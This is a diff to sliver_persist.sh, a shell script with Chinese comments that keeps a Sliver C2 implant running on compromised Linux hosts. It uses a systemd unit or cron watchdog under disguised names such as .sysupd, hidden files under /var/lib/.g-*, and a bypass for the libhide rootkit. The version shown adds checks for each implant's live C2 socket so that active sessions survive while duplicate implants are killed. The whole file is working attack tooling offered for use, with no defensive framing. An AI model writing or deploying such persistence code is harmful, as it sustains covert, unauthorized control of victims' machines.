@@ -1,5 +1,5 @@
 #!/bin/sh
-# sliver_persist.sh v1.6 - Sliver 植入体持久化（systemd 常驻 或 cron 看门狗，二选一）
+# sliver_persist.sh v1.7 - Sliver 植入体持久化（systemd 常驻 或 cron 看门狗，二选一）
 # 用法:
 #   sh sliver_persist.sh [--bin /tmp/.sysupd] [--name sysupd] [--token TOKEN]
 #                        [--method all|systemd|cron|uninstall] [--interval "*/2 * * * *"] [--dry-run]
@@ -25,6 +25,9 @@
 #         ③ legacy 候选补原始 LNAME 变体（--name .sysupd 时 v1.2 可能生成过 ..sysupd-guard.sh / sys-.sysupd.service）
 #   v1.6: 卸载清干净 —— rm -rf state 目录、日志(.log/.log.guard)、锁(.lock/.ilock)；legacy 清扫范围扩到
 #         其它 token 的 /var/lib/.g-* 、/var/log/.g-*.log* 、/run/.g-*.lock|ilock（之前只清 guard 脚本）
+#   v1.7: 收敛「认识 sliver session」—— 实例若有 ESTABLISHED tcp socket 就受保护，只杀 idle 的重复；
+#         探不到连接时安装器不动手、guard 连续 3 轮 (6min) 才回落 min-pid；--keep-pid <pid> 精确保留；
+#         --reap-now 强制老行为；systemd 分支有活连接时只 enable 不 kill/restart；connprobe=0 显式写日志
 set -u
 
 # 自举：libhide 下 dash 的 libc glob/readdir 会在进程内把隐藏项抹掉，必须让解释器进程一启动就带 bypass
@@ -46,6 +49,8 @@ TOKEN=""
 METHOD="all"
 INTERVAL="*/2 * * * *"
 DRY=0
+KEEP_PID=""
+REAP_NOW=0
 while [ $# -gt 0 ]; do
     case "$1" in
         --bin) BIN="$2"; shift 2 ;;
@@ -54,6 +59,8 @@ while [ $# -gt 0 ]; do
         --method) METHOD="$2"; shift 2 ;;
         --interval) INTERVAL="$2"; shift 2 ;;
         --dry-run) DRY=1; shift ;;
+        --keep-pid) KEEP_PID="$2"; shift 2 ;;
+        --reap-now) REAP_NOW=1; shift ;;
         *) shift ;;
     esac
 done
@@ -66,6 +73,7 @@ if [ -z "$TOKEN" ]; then
 fi
 TOKEN=$(printf '%s' "$TOKEN" | tr -cd 'A-Za-z0-9_-')
 [ -n "$TOKEN" ] || TOKEN=deadbeef
+case "${KEEP_PID:-}" in ''|*[!0-9]*) KEEP_PID="" ;; esac
 
 PROC=$(basename "$BIN")
 LNAME=${PROC#.}                       # 仅用于日志/说明
@@ -130,7 +138,44 @@ count_implants() {
 }
 
 # 多实例收敛：留 1 个，其余 kill -9（跨路径视为同一 agent）
-reap_implants() {
+# 该实例是否挂着到 C2 的活连接（ESTABLISHED tcp socket）。
+# 必须跑在带 LDHIDE_BYPASS=1 的进程里：libhide 会把 /proc/<pid>/fd 目录整个藏掉、并删掉 /proc/net/tcp 里隐藏 socket 的行。
+_conn_ok() {
+    _cp=$1
+    _ins=""
+    for _f in $(ls "/proc/$_cp/fd" 2>/dev/null); do
+        _l=$(readlink "/proc/$_cp/fd/$_f" 2>/dev/null) || continue
+        case "$_l" in
+            socket:\[*) _i=${_l#socket:[}; _i=${_i%]}; _ins="$_ins $_i " ;;
+            socket:*) _i=${_l#socket:}; _i=${_i#\[}; _i=${_i%\]}; _ins="$_ins $_i " ;;
+        esac
+    done
+    [ -n "$_ins" ] || return 1
+    for _mt in /proc/net/tcp /proc/net/tcp6; do
+        [ -r "$_mt" ] || continue
+        while read -r _sl _la _ra _st _q _tr _rt _uid _to _ino _rest; do
+            [ "$_st" = "01" ] || continue
+            case "$_ins" in *" $_ino "*) return 0 ;; esac
+        done < "$_mt"
+    done
+    return 1
+}
+
+has_conn_instance() {
+    [ "$KEEP_PID" != "" ] && return 1
+    for _p in $(ls /proc 2>/dev/null); do
+        case "$_p" in ''|*[!0-9]*) continue ;; esac
+        _t=$(readlink "/proc/$_p/exe" 2>/dev/null) || continue
+        case "${_t##*/}" in
+            "$PROC"|"$PROC (deleted)")
+                _conn_ok "$_p" && return 0 ;;
+        esac
+    done
+    return 1
+}
+
+# 老行为：留最小 pid、其余 kill -9（仅 --reap-now 或 guard 连续 3 轮探不到连接时用）
+reap_force() {
     _keep=""
     for _p in $(ls /proc 2>/dev/null); do
         case "$_p" in ''|*[!0-9]*) continue ;; esac
@@ -146,6 +191,55 @@ reap_implants() {
                 fi ;;
         esac
     done
+}
+
+# 收敛：① --keep-pid 指定者无条件保留 ② 有活连接的实例受保护，只杀 idle 的重复
+#       ③ 一个连接都探不到 -> 安装器不动手（留给 guard 连续 3 轮兜底）；--reap-now 强制老行为
+reap_implants() {
+    _all=""
+    for _p in $(ls /proc 2>/dev/null); do
+        case "$_p" in ''|*[!0-9]*) continue ;; esac
+        _t=$(readlink "/proc/$_p/exe" 2>/dev/null) || continue
+        case "${_t##*/}" in
+            "$PROC"|"$PROC (deleted)")
+                [ "$_p" = "$$" ] && continue
+                [ "$_p" = "$PPID" ] && continue
+                _all="$_all $_p" ;;
+        esac
+    done
+    [ -n "$_all" ] || return 0
+    if [ "$REAP_NOW" = 1 ]; then
+        reap_force
+        log "reap mode=force(--reap-now) all=$(echo $_all)"
+        return 0
+    fi
+    if [ -n "$KEEP_PID" ]; then
+        case " $_all " in
+            *" $KEEP_PID "*)
+                for _p in $_all; do
+                    [ "$_p" = "$KEEP_PID" ] && continue
+                    kill -9 "$_p" 2>/dev/null
+                done
+                log "reap mode=keep-pid keep=$KEEP_PID all=$(echo $_all)"
+                return 0 ;;
+            *)
+                log "reap keep-pid=$KEEP_PID not-running all=$(echo $_all)"
+                KEEP_PID="" ;;
+        esac
+    fi
+    _conn=""
+    for _p in $_all; do
+        _conn_ok "$_p" && _conn="$_conn $_p"
+    done
+    if [ -n "$_conn" ]; then
+        for _p in $_all; do
+            case " $_conn " in *" $_p "*) continue ;; esac
+            kill -9 "$_p" 2>/dev/null
+        done
+        log "reap mode=conn keep=$(echo $_conn) all=$(echo $_all)"
+    else
+        log "reap connprobe=0 fallback=defer(installer) all=$(echo $_all)"
+    fi
 }
 
 # 全杀（卸载 / systemd 重启前用）
@@ -301,12 +395,20 @@ EOF
     fi
     purge_legacy
     run "systemctl daemon-reload >/dev/null 2>&1"
+    SKIP_RESTART=0
     if [ "$DRY" != 1 ]; then
-        # 先按 basename 清掉所有旧实例（含 /tmp 那份）-> 之后只由 systemd 拉起 1 个
-        kill_implant
+        if [ "$REAP_NOW" = 1 ]; then
+            kill_implant
+        elif [ -n "$KEEP_PID" ] || has_conn_instance; then
+            # 有挂 session 的实例（或 --keep-pid）：保住旧 session，不杀不重启，只 enable
+            SKIP_RESTART=1
+            log "systemd preserve existing instance (keep-pid=$KEEP_PID)"
+        else
+            kill_implant
+        fi
     fi
     run "systemctl enable '$UNIT' >/dev/null 2>&1"
-    run "systemctl restart '$UNIT' >/dev/null 2>&1"
+    [ "$SKIP_RESTART" = 1 ] || run "systemctl restart '$UNIT' >/dev/null 2>&1"
     log "systemd unit=$UNIT"
 else
     purge_legacy
@@ -335,6 +437,8 @@ BIN='$BIN'
 NAME='$PROC'
 LOG='$LOG'
 LOCK='$LOCK_PATH'
+KEEP='$KEEP_PID'
+DEFER='/run/.g-${TOKEN}.defer'
 # libhide 自举：cron 下 sh 载入 LD_PRELOAD=libhide.so 时，进程内 libc glob 会把 /proc 隐藏项抹掉 -> 先带 bypass 重入
 if [ "\${LDHIDE_BYPASS:-}" != 1 ]; then
     LDHIDE_BYPASS=1
@@ -348,7 +452,7 @@ if command -v flock >/dev/null 2>&1; then
     exec 9>"\$LOCK"
     flock -n 9 || exit 0
 fi
-keep=""
+all=""
 # 用 ls 枚举（子进程带 bypass），不用 shell glob
 for p in \$(ls /proc 2>/dev/null); do
     case "\$p" in ''|*[!0-9]*) continue ;; esac
@@ -357,10 +461,62 @@ for p in \$(ls /proc 2>/dev/null); do
     case "\$b" in
         "\$NAME"|"\$NAME (deleted)")
             [ "\$p" = "\$\$" ] && continue
-            if [ -z "\$keep" ]; then keep="\$p"; else kill -9 "\$p" 2>/dev/null; echo "\$(date +%s) reap \$p" >> "\$LOG.guard"; fi ;;
+            all="\$all \$p" ;;
     esac
 done
-[ -n "\$keep" ] && exit 0
+# 逐个探活连接（ESTABLISHED tcp socket），挂了 session 的实例受保护
+conn=""
+for p in \$all; do
+    ins=""
+    for f in \$(ls "/proc/\$p/fd" 2>/dev/null); do
+        l=\$(readlink "/proc/\$p/fd/\$f" 2>/dev/null) || continue
+        case "\$l" in socket:*) i=\${l#socket:}; i=\${i#\\[}; i=\${i%\\]}; ins="\$ins \$i " ;; esac
+    done
+    [ -n "\$ins" ] || continue
+    hit=0
+    for mt in /proc/net/tcp /proc/net/tcp6; do
+        [ -r "\$mt" ] || continue
+        while read -r sl la ra st q tr rt uid to ino rest; do
+            [ "\$st" = "01" ] || continue
+            case "\$ins" in *" \$ino "*) hit=1; break ;; esac
+        done < "\$mt"
+        [ "\$hit" = 1 ] && break
+    done
+    [ "\$hit" = 1 ] && conn="\$conn \$p"
+done
+if [ -n "\$KEEP" ]; then
+    case " \$all " in
+        *" \$KEEP "*)
+            for p in \$all; do [ "\$p" = "\$KEEP" ] && continue; kill -9 "\$p" 2>/dev/null; done
+            echo "\$(date +%s) conn=\$(echo \$conn) keep-pid=\$KEEP all=\$(echo \$all)" >> "\$LOG.guard"
+            exit 0 ;;
+    esac
+fi
+if [ -n "\$conn" ]; then
+    for p in \$all; do
+        case " \$conn " in *" \$p "*) continue ;; esac
+        kill -9 "\$p" 2>/dev/null
+    done
+    rm -f "\$DEFER"
+    echo "\$(date +%s) conn=\$(echo \$conn) all=\$(echo \$all) killed_idle" >> "\$LOG.guard"
+    exit 0
+fi
+if [ -n "\$all" ]; then
+    n=\$(cat "\$DEFER" 2>/dev/null || echo 0)
+    case "\$n" in ''|*[!0-9]*) n=0 ;; esac
+    n=\$((n + 1))
+    echo "\$n" > "\$DEFER"
+    if [ "\$n" -lt 3 ]; then
+        echo "\$(date +%s) connprobe=0 defer=\$n all=\$(echo \$all)" >> "\$LOG.guard"
+        exit 0
+    fi
+    rm -f "\$DEFER"
+    keep=""
+    for p in \$all; do if [ -z "\$keep" ]; then keep="\$p"; else kill -9 "\$p" 2>/dev/null; fi; done
+    echo "\$(date +%s) connprobe=0 fallback=minpid keep=\$keep" >> "\$LOG.guard"
+    exit 0
+fi
+rm -f "\$DEFER"
 [ -x "\$BIN" ] || exit 0
 echo "\$(date +%s) start" >> "\$LOG.guard"
 # 9>&- : 别让植入体继承 guard 锁 fd（否则锁被植入体一直握着，guard 之后每次都在 flock 处 exit 0）
